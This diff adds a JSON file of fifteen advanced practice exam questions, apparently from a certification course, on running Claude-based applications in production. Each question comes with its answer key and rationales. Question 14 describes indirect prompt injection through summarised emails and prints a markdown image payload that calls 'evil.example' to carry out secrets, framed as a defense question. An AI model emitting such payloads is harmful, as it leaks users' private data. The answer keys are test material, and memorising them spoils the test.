@@ -1,0 +1,608 @@
+{
+  "cert": "CCDV-F",
+  "setNumber": 6,
+  "title": "Evening Deep-Dive 2: Resilience & Operations",
+  "slot": "evening",
+  "day": 2,
+  "difficulty": "advanced",
+  "recommendedMinutes": 25,
+  "questions": [
+    {
+      "id": "CCDV-F-S06-01",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Applications and Integration",
+      "topics": [
+        "Idempotency",
+        "Tool retries"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A checkout agent calls a `refund_payment` tool whose upstream payment API times out after charging back the customer, leaving the agent uncertain whether the refund succeeded. Retrying blindly creates double refunds. What engineering fix prevents duplicates?",
+      "options": [
+        "Ask Claude to remember inside prose whether the previous network socket dropped cleanly.",
+        "Lower the HTTP timeout to 500 milliseconds so failures surface faster before retrying twice.",
+        "Attach a deterministic idempotency key per refund intent so retried calls execute at most once.",
+        "Switch the model from Sonnet to Haiku so duplicate tool calls cost less per API request."
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "State-changing tools called inside retryable agent loops must enforce server-side idempotency keys (plus status lookup) so network timeouts never trigger duplicate side effects.",
+      "missingCheck": "Design every mutating tool (`charge`, `refund`, `send_email`) to be idempotent or queryable before retrying.",
+      "optionRationales": [
+        "Incorrect: The model has no visibility into whether a timed-out HTTP request committed remotely.",
+        "Incorrect: Aggressive timeouts trigger even more ambiguous failures and increase duplicate-refund risk.",
+        "Correct: Idempotency keys guarantee downstream payment APIs deduplicate retried requests safely.",
+        "Incorrect: Model pricing does not prevent real-world financial loss from double-executed refunds."
+      ],
+      "keyPoints": [
+        "idempotency key",
+        "mutating tool",
+        "safe retries"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-02",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Applications and Integration",
+      "topics": [
+        "High availability",
+        "Multi-cloud failover"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A Tier-1 customer support service runs primary traffic on Anthropic Direct API and needs graceful failover during a prolonged regional/provider outage without rewriting application prompts. Which design provides clean portability?",
+      "options": [
+        "Abstract the LLM client behind an adapter interface routing across Direct API and Bedrock/Vertex.",
+        "Duplicate the entire business logic microservice separately for every cloud endpoint URL.",
+        "Hardcode vendor-specific retry sleep loops inline inside every React browser component.",
+        "Poll the public marketing website every second using headless Chrome to check uptime."
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Encapsulating provider auth, model IDs, and minor API differences behind a thin adapter layer lets teams fail over between Direct API, Bedrock, Vertex AI, and Foundry cleanly.",
+      "missingCheck": "Test failover adapters regularly with parity evals because minor parameter/guardrail differences exist across clouds.",
+      "optionRationales": [
+        "Correct: A unified adapter isolates auth, model ID mapping, and circuit-breaking failover cleanly.",
+        "Incorrect: Duplicating business logic creates drift and multiplies maintenance burden during incidents.",
+        "Incorrect: Client-side React code must never hold API keys or orchestrate cloud-provider failover.",
+        "Incorrect: Scraping a marketing site does not verify API readiness or trigger automatic circuit breaking."
+      ],
+      "keyPoints": [
+        "adapter layer",
+        "multi-cloud failover",
+        "parity"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-03",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Applications and Integration",
+      "topics": [
+        "Async streaming",
+        "Backpressure"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A FastAPI proxy forwards concurrent SSE streams from Claude to slow corporate clients behind throttled mobile links. Under load, memory usage climbs rapidly until pods OOM-kill. Which TWO causes and fixes address streaming backpressure?",
+      "options": [
+        "Load every historical chat attachment into Python RAM before opening the outbound SSE socket.",
+        "Avoid buffering unbounded response chunks in memory; stream incrementally with bounded queues.",
+        "Disable kernel TCP flow control flags and increase pod swap space to 128 GB permanently.",
+        "Spawn a brand-new OS process per incoming token delta chunk to spread heap memory.",
+        "Enforce max concurrent stream limits and per-stream timeouts so slow clients shed gracefully."
+      ],
+      "correctIndices": [
+        1,
+        4
+      ],
+      "concept": "High-concurrency SSE proxies require end-to-end streaming with bounded buffers, concurrency caps, and timeouts so slow consumers cannot exhaust server memory.",
+      "missingCheck": "Load-test SSE gateways with simulated slow clients to verify memory stays flat under backpressure.",
+      "optionRationales": [
+        "Incorrect: Pre-loading every attachment into RAM accelerates OOM crashes dramatically under load.",
+        "Correct: Bounded queues and incremental flushing propagate backpressure instead of ballooning process RAM.",
+        "Incorrect: Disabling flow control and relying on huge swap space causes severe latency collapse.",
+        "Incorrect: Spawning a process per token delta incurs catastrophic OS overhead and crashes hosts rapidly.",
+        "Correct: Concurrency caps and timeouts prevent stalled clients from monopolizing sockets and memory."
+      ],
+      "keyPoints": [
+        "backpressure",
+        "bounded queues",
+        "OOM"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-04",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Agents and Workflows",
+      "topics": [
+        "Durable workflows",
+        "Checkpointing"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An overnight migration agent runs for 45 minutes across dozens of repositories. If a Kubernetes worker node evicts mid-run, the entire job currently restarts from step zero and wastes hours. Which architecture enables safe resumption?",
+      "options": [
+        "Disable Kubernetes node draining and remove readiness probes across the cluster.",
+        "Persist serialized messages, completed tool results, and step cursors after each turn.",
+        "Keep all agent state exclusively inside Python module-level global variables in RAM.",
+        "Ask the agent to re-read its own terminal scrollback buffer after container restarts."
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Durable agent orchestration checkpoints conversation history, tool outputs, pending IDs, and task cursor state to persistent storage after each step for idempotent recovery.",
+      "missingCheck": "Store checkpoints at turn boundaries alongside idempotency keys so crashed workers resume cleanly without duplicating side effects.",
+      "optionRationales": [
+        "Incorrect: Disabling cluster maintenance breaks node security patching and still fails on hardware crashes.",
+        "Correct: Checkpointing turn state and cursors lets a replacement worker pick up right after the last committed step.",
+        "Incorrect: In-memory globals vanish instantaneously when a pod is evicted or restarted.",
+        "Incorrect: Ephemeral container scrollback is lost on eviction and unsuitable for structured recovery."
+      ],
+      "keyPoints": [
+        "checkpointing",
+        "durable agent",
+        "crash recovery"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-05",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Agents and Workflows",
+      "topics": [
+        "Code Execution",
+        "Context efficiency"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An analytics agent must join 100,000 log lines returned by a search tool, filter anomalies, and compute percentiles. Passing raw logs into the message history overflows context and wastes tokens. How does pairing Code Execution solve this?",
+      "options": [
+        "Send all 100,000 lines ten separate times across ten parallel Haiku calls to sum averages.",
+        "Truncate the log file randomly to the first twenty rows and extrapolate final percentiles.",
+        "Store raw log text permanently inside the system prompt so caching lowers token volume.",
+        "Process and aggregate raw data programmatically inside the sandbox, returning concise summaries."
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Programmatic filtering and aggregation inside a Code Execution sandbox keeps bulky raw datasets out of the LLM context window while returning exact computed results.",
+      "missingCheck": "Keep large intermediate datasets inside code/storage rather than streaming raw rows through model context.",
+      "optionRationales": [
+        "Incorrect: Naive chunk averaging cannot compute exact global percentiles accurately without merging distributions.",
+        "Incorrect: Random twenty-row truncation skews percentiles and misses critical rare anomalies.",
+        "Incorrect: Inserting per-query raw logs into the system prompt breaks caching and blows out context limits.",
+        "Correct: Sandboxed code reduces 100,000 rows deterministically into exact compact metrics for reasoning."
+      ],
+      "keyPoints": [
+        "Code Execution",
+        "aggregation",
+        "context bloat"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-06",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Prompt and Context Engineering",
+      "topics": [
+        "Structured Outputs",
+        "Schema evolution"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Two microservices consume the same Structured Outputs extraction schema stored in a shared registry. Adding a brand-new required field directly breaks older consumers reading historical cached records. How should schemas evolve safely?",
+      "options": [
+        "Remove type constraints and revert to untyped markdown bullets for maximum flexibility.",
+        "Introduce a versioned schema (e.g., `v2`) or add new attributes as optional/nullable first.",
+        "Overwrite the existing field name silently in place without bumping any schema version.",
+        "Hardcode default mock strings inside the system prompt for missing historical values."
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Safe schema evolution follows standard API compatibility rules: version breaking changes explicitly or add new properties as optional/nullable before deprecating old shapes.",
+      "missingCheck": "Version prompt templates alongside their Structured Outputs schemas so eval comparisons and rollbacks stay clean.",
+      "optionRationales": [
+        "Incorrect: Dropping strict schemas forfeits machine-consumable type guarantees across services.",
+        "Correct: Versioning schemas or making additions nullable preserves backward compatibility cleanly.",
+        "Incorrect: Renaming or breaking fields in place immediately crashes existing downstream consumers.",
+        "Incorrect: Fabricated mock defaults corrupt analytics and obscure whether data actually existed."
+      ],
+      "keyPoints": [
+        "schema evolution",
+        "versioning",
+        "backward compatibility"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-07",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Prompt and Context Engineering",
+      "topics": [
+        "Context management",
+        "Prompt Caching"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "An agent runs a 30-turn coding session where giant 25K-token test outputs pile up in history. Clearing old tool outputs on every single turn keeps token counts small, yet suddenly wipes out Prompt Caching hits. Which TWO strategies balance context size and caching?",
+      "options": [
+        "Delete and rewrite the system prompt instructions randomly whenever a test command fails.",
+        "Keep static tools, system rules, and codebase map ahead of the dynamic pruning boundary.",
+        "Compact or prune old tool outputs only at batched threshold intervals rather than every turn.",
+        "Disable Prompt Caching globally whenever conversation length exceeds three user turns.",
+        "Insert a fluctuating Unix epoch millisecond counter inside the very first tool description."
+      ],
+      "correctIndices": [
+        1,
+        2
+      ],
+      "concept": "Editing early messages invalidates downstream cache entries; batching compaction at periodic thresholds while keeping the earliest stable prefix untouched maximizes both savings.",
+      "missingCheck": "Measure net total cost (cache reads + writes + uncached input) before triggering aggressive turn-by-turn pruning.",
+      "optionRationales": [
+        "Incorrect: Rewriting the system prompt on failures destroys caching and destabilizes agent behavior.",
+        "Correct: Keeping tools and stable instructions prior to the pruned zone preserves high-value prefix cache hits.",
+        "Correct: Periodic batched compaction avoids thrashing the message cache on every single turn.",
+        "Incorrect: Long multi-turn conversations are exactly where Prompt Caching delivers its largest cost savings.",
+        "Incorrect: A fluctuating timestamp at byte zero guarantees 0% cache hit rates across the entire session."
+      ],
+      "keyPoints": [
+        "cache thrashing",
+        "batched compaction",
+        "prefix stability"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-08",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Model Selection and Optimization",
+      "topics": [
+        "Model upgrade",
+        "Eval-gated rollout"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A team plans to upgrade a production contract-review service from an older Sonnet snapshot to `claude-sonnet-5-6` and adopt Adaptive Thinking. What rollout discipline verifies quality, latency, and cost before switching 100% of users?",
+      "options": [
+        "Run golden evals comparing both snapshots, shadow-traffic test, and ramp via canary cohorts.",
+        "Disable token `usage` logging during migration so dashboards look cleaner post-cutover.",
+        "Delete old prompt templates immediately before capturing baseline accuracy metrics.",
+        "Swap the model ID straight in production Friday night and inspect Twitter for user complaints."
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Model upgrades can shift verbosity, tool eagerness, or instruction sensitivity; validate offline with golden evals, shadow/canary compare real latency and cost, and keep rollback ready.",
+      "missingCheck": "Pin explicit model snapshot IDs in production so upstream releases never change app behavior unexpectedly.",
+      "optionRationales": [
+        "Correct: Offline eval parity, shadow comparison, and canary rollout verify accuracy, speed, and spend safely.",
+        "Incorrect: Hiding `usage` metrics blinds the team to cost or thinking-token spikes after upgrading.",
+        "Incorrect: Removing baselines prevents rollback and makes detecting subtle regressions impossible.",
+        "Incorrect: Unvalidated Friday cutovers risk silent regressions in contract accuracy and billing spikes."
+      ],
+      "keyPoints": [
+        "model migration",
+        "canary rollout",
+        "eval gate"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-09",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Eval, Testing, and Debugging",
+      "topics": [
+        "Root-cause analysis",
+        "Tool regression"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "After a routine release, an agent's task completion rate drops from 91% to 68%. Traces show Claude keeps calling `search_orders` with an obsolete parameter name `order_ref` instead of `order_id`. What is the fastest diagnostic step?",
+      "options": [
+        "Upgrade directly to `claude-fable-5-2` without checking whether the schema changed.",
+        "Diff the deployed tool JSON schemas, prompt template, and pinned model ID against last green build.",
+        "Increase `temperature` to 1.0 hoping the agent guesses the renamed parameter randomly.",
+        "Mute all `is_error` tool responses so validation failures stop interrupting the loop."
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "When tool-call regressions spike suddenly, trace diffs of tool schemas, prompt templates, and model snapshots pinpoint drift far faster than changing models blindly.",
+      "missingCheck": "Version and log schema hashes alongside prompt hashes on every trace so mismatched interfaces surface immediately.",
+      "optionRationales": [
+        "Incorrect: Paying for Fable avoids diagnosing a simple broken interface contract between prompt and tool.",
+        "Correct: Diffing schemas, prompt instructions, and model version isolates whether drift caused `order_ref` calls.",
+        "Incorrect: Higher randomness does not reconcile a mismatched parameter name between schema and prompt.",
+        "Incorrect: Suppressing `is_error` hides failures and drives silent wrong-answer rates even higher."
+      ],
+      "keyPoints": [
+        "trace diff",
+        "schema drift",
+        "root cause"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-10",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Eval, Testing, and Debugging",
+      "topics": [
+        "Observability",
+        "Online evals"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A production RAG platform passes offline CI checks cleanly yet user thumbs-down ratings climb slowly over a month. Which TWO online monitoring signals detect real-world quality drift earliest?",
+      "options": [
+        "Tracking sampled trace evaluations (groundedness, refusal rate, tool errors) continuously.",
+        "Monitoring user correction signals such as follow-up rephrasing, edits, and escalations.",
+        "Counting total HTTP 200 responses while ignoring thumbs-down events and escalations.",
+        "Checking only whether container CPU utilization remains below 40% across pods.",
+        "Measuring raw character count of the static `system` prompt once per fiscal quarter."
+      ],
+      "correctIndices": [
+        0,
+        1
+      ],
+      "concept": "Offline evals cannot capture shifting user queries or stale knowledge bases; pairing sampled online evals with implicit user friction signals catches silent quality decay fast.",
+      "missingCheck": "Feed real production failure traces back into your versioned golden eval suite to close the improvement loop.",
+      "optionRationales": [
+        "Correct: Continuous sampled grading spots rising ungrounded answers, refusals, or tool errors early.",
+        "Correct: Explicit edits, rephrased follow-ups, and escalations expose dissatisfaction before churn accelerates.",
+        "Incorrect: HTTP 200 confirms API transport only—wrong or hallucinated replies still return 200 OK.",
+        "Incorrect: Low CPU load indicates idle infrastructure, not accurate or helpful model answers.",
+        "Incorrect: Quarterly system-prompt length checks cannot detect real-time RAG or user-query drift."
+      ],
+      "keyPoints": [
+        "online evals",
+        "quality drift",
+        "implicit feedback"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-11",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Tools and MCPs",
+      "topics": [
+        "MCP error design",
+        "Recovery hints"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An MCP billing tool fails transiently when an external invoice API rate-limits requests, and fails permanently when an invoice ID format is invalid. How should its `isError: true` payload help Claude decide whether to retry?",
+      "options": [
+        "Return structured JSON with `error_code`, `retryable` boolean, and actionable fix hints.",
+        "Return HTTP 200 with a fake zero-dollar invoice so the workflow finishes smoothly.",
+        "Terminate the MCP connection silently without sending any response frame back.",
+        "Return identical generic text `\"error\"` for every failure so responses stay compact."
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Actionable MCP errors distinguish transient vs. permanent conditions (`error_code`, `retryable`, expected format/range), enabling Claude to self-correct inputs or stop retrying cleanly.",
+      "missingCheck": "Avoid vague `\"failed\"` strings in `isError` responses; tell the model clearly what failed and what valid recovery looks like.",
+      "optionRationales": [
+        "Correct: Structured error codes plus `retryable` hints guide smart retries and immediate user-facing clarity.",
+        "Incorrect: Fabricating zero-dollar invoice records corrupts financial reporting and hides outages.",
+        "Incorrect: Silently dropping responses hangs the MCP client until RPC timeout.",
+        "Incorrect: Generic `\"error\"` text leaves Claude guessing whether to fix arguments or retry unchanged."
+      ],
+      "keyPoints": [
+        "isError",
+        "retryable",
+        "structured errors"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-12",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Tools and MCPs",
+      "topics": [
+        "MCP Resources",
+        "URI templates"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An MCP server exposes thousands of service runbooks stored in Git. Loading every runbook into `tools` descriptions bloats the prompt, while creating a dynamic read endpoint avoids stuffing everything upfront. Which MCP feature fits parameterized read-only lookups?",
+      "options": [
+        "Returning raw runbook files inside the initial MCP JSON-RPC `initialize` capability block.",
+        "Hardcoding a separate dedicated write Tool for every individual runbook paragraph.",
+        "Exposing MCP Resource URI templates (e.g., `runbook://{service}/{topic}`) for on-demand reads.",
+        "Pasting all runbook markdown bodies concatenated inside one single MCP `Prompt` description."
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "MCP Resource templates (`resources/templates/list` + `resources/read`) let clients load parameterized read-only context on demand without bloating tool catalogs.",
+      "missingCheck": "Use Resources for read-only URI-addressed data, Tools for executable actions, and Prompts for reusable workflow templates.",
+      "optionRationales": [
+        "Incorrect: The `initialize` handshake negotiates protocol capabilities only, not bulk document contents.",
+        "Incorrect: Creating thousands of write tools destroys tool-selection accuracy and misuses the write primitive.",
+        "Correct: URI templates expose thousands of read-only runbooks cleanly for targeted on-demand retrieval.",
+        "Incorrect: Stuffing every runbook into one prompt description wastes tokens on irrelevant documents."
+      ],
+      "keyPoints": [
+        "MCP resources",
+        "URI templates",
+        "on-demand context"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-13",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Claude Code",
+      "topics": [
+        "CI gates",
+        "Review automation"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A platform team deploys Claude Code in CI to flag critical security issues on pull requests and fail the check job automatically only when `severity == \"critical\"` appears. How should the workflow enforce that CI gate deterministically?",
+      "options": [
+        "Ignore exit codes entirely and let reviewers notice buried warnings inside 2,000-line logs.",
+        "Ask Claude inside the prompt to remember to run `kill -9` on the GitHub Actions host runner.",
+        "Request JSON output via `-p --output-format json`, parse findings in CI code, and exit non-zero on critical.",
+        "Count the number of exclamation marks in Claude's markdown reply to infer bug severity."
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Combine headless structured output with deterministic CI script logic to evaluate severities and control merge-blocking exit codes predictably.",
+      "missingCheck": "Keep merge-gating decisions inside deterministic pipeline code parsing typed JSON rather than scraping prose cues.",
+      "optionRationales": [
+        "Incorrect: Burying warnings in raw logs without failing checks allows critical vulnerabilities to merge.",
+        "Incorrect: Letting an LLM kill the CI runner process produces noisy infrastructure failures without clear reports.",
+        "Correct: Parsing structured JSON in CI and returning a non-zero exit code enforces reliable branch protection.",
+        "Incorrect: Exclamation-mark counts are meaningless heuristics prone to constant false positives."
+      ],
+      "keyPoints": [
+        "CI gate",
+        "exit code",
+        "structured JSON"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-14",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Security and Safety",
+      "topics": [
+        "Exfiltration defense",
+        "Markdown rendering"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "An internal web UI renders Claude's markdown responses verbatim inside users' browsers after Claude summarizes untrusted external emails. Attackers try injecting `![img](https://evil.example/?data=...)` to exfiltrate secrets. Which TWO defenses block this attack?",
+      "options": [
+        "Disable Content-Security-Policy headers so external tracking pixels load cleanly.",
+        "Set `temperature` to zero so Claude refuses to render exclamation points in markdown.",
+        "Grant the rendered iframe `allow-same-origin` and `allow-scripts` with user auth cookies.",
+        "Sanitize rendered markdown/HTML and restrict or proxy external image loads with strict CSP.",
+        "Strip or block untrusted outbound URL query strings generated from sensitive tool data."
+      ],
+      "correctIndices": [
+        3,
+        4
+      ],
+      "concept": "Even without write tools, indirect prompt injection can exfiltrate context via auto-loaded markdown images or crafted links; strict HTML sanitization and Content-Security-Policy (CSP) close this channel.",
+      "missingCheck": "Treat LLM-generated markdown/HTML as untrusted browser content and enforce CSP `img-src` / link sanitization.",
+      "optionRationales": [
+        "Incorrect: Disabling CSP directly enables automatic external image requests carrying leaked query data.",
+        "Incorrect: Lowering temperature does not prevent injected email instructions from generating image links.",
+        "Incorrect: Giving untrusted rendered HTML full same-origin script access escalates the risk to full XSS.",
+        "Correct: Sanitizing markdown and enforcing strict CSP blocks browsers from fetching attacker-controlled image URLs.",
+        "Correct: Blocking arbitrary outbound URLs constructed from private tool context stops silent exfiltration."
+      ],
+      "keyPoints": [
+        "markdown exfiltration",
+        "CSP",
+        "sanitization"
+      ]
+    },
+    {
+      "id": "CCDV-F-S06-15",
+      "cert": "CCDV-F",
+      "week": 2,
+      "day": 2,
+      "slot": "evening",
+      "setNumber": 6,
+      "difficulty": "advanced",
+      "domain": "Security and Safety",
+      "topics": [
+        "Secrets handling",
+        "Agent sandboxes"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An autonomous coding agent executes shell commands inside a CI job to run integration tests. Currently the container inherits every long-lived production cloud credential in `os.environ`. How should secrets exposure be hardened?",
+      "options": [
+        "Save production keys into `.claude/settings.json` so Claude knows which values to avoid printing.",
+        "Base64-encode every environment secret once while keeping identical admin IAM privileges.",
+        "Print `env` at job startup so engineers can inspect which credentials remain visible.",
+        "Scrub unnecessary env vars, inject short-lived scoped tokens, and isolate agent shell execution."
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Coding agents running shell commands should execute with scrubbed environments, ephemeral least-privilege credentials (e.g., OIDC short-lived tokens), and zero long-lived production secrets.",
+      "missingCheck": "Keep secrets out of agent-accessible env vars and prompt context; broker privileged calls outside the sandbox.",
+      "optionRationales": [
+        "Incorrect: Putting keys inside `.claude/settings.json` commits secrets directly into prompt context and Git.",
+        "Incorrect: Encoding does not restrict IAM authority or stop an agent from reading and sending the encoded string.",
+        "Incorrect: Dumping `env` into logs leaks every active credential straight into CI log storage.",
+        "Correct: Env scrubbing, short-lived scoped tokens, and sandbox isolation minimize blast radius radically."
+      ],
+      "keyPoints": [
+        "env scrubbing",
+        "short-lived tokens",
+        "CI sandbox"
+      ]
+    }
+  ]
+}
